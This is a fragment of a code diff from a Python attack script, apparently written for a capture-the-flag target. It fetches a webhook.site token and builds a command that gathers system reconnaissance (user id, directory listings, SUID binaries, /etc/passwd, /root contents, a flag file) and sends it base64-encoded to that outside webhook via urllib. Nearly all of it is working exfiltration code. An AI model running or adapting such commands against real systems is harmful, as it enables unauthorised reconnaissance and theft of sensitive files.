@@ -19,6 +19,10 @@ def http(url, data=None, ctype=None, method=None):
         return -1, 'ERR '+repr(e)
 try:
     s,b=http('https://webhook.site/token')
+    log('WH_TOKEN_GET', f"{s} {b[:300]!r}")
+    if s != 200 or not b.strip().startswith('{'):
+        s,b=http('https://webhook.site/token', data='{}', ctype='application/json')
+        log('WH_TOKEN_POST', f"{s} {b[:300]!r}")
     uuid=json.loads(b)['uuid']
     log('WH_UUID', uuid)
     recon_cmd = "(id; echo ---; pwd; echo ---; ls -la /app; echo ---; ls -la /app/* 2>/dev/null | head -80; echo ---; find / -perm -4000 -type f 2>/dev/null; echo ---; head -30 /etc/passwd; echo ---; ls -la /root/ 2>&1; echo ---; cat /root/flag.txt 2>&1) > /tmp/recon.txt 2>&1; python3 -c \"import urllib.request,base64; d=open('/tmp/recon.txt','rb').read(); urllib.request.urlopen(urllib.request.Request('https://webhook.site/"+uuid+"', data=base64.b64encode(d), headers={'User-Agent':'x','Content-Type':'text/plain'}), timeout=25)\""
